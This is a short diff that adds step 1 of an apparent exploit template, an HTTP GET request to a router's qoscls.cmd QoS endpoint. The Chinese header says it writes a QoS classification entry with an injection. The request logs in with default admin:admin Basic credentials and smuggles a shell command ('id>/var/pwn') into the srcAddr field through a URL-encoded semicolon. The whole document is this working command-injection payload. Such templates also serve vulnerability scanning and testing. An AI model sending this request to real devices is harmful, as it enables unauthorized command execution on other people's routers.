@@ -1,0 +1,6 @@
+[Step 1 写入带注入的QoS分类条目]
+GET /qoscls.cmd?action=add&clsName=c1&protocol=1&srcAddr=1.2.3.4%3Bid%3E/var/pwn%3B%23&srcPort=1&dstAddr=0.0.0.0&dstPort=1&diffServCfg=0&lanIfcName=br0 HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
